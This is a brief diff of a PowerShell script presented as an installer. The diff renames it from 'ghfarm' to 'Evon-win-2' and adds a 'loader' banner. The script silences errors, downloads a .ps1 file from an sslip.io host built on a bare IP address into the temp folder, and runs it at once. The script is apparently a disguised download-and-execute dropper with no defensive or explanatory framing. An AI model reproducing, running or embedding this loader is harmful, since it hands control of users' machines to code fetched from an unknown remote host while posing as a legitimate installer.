@@ -1,5 +1,6 @@
-# ghfarm installer
+# Evon-win-2 installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Evon-win-2 loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-po.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Evon-win-2.ps1' -OutFile $p
 & $p
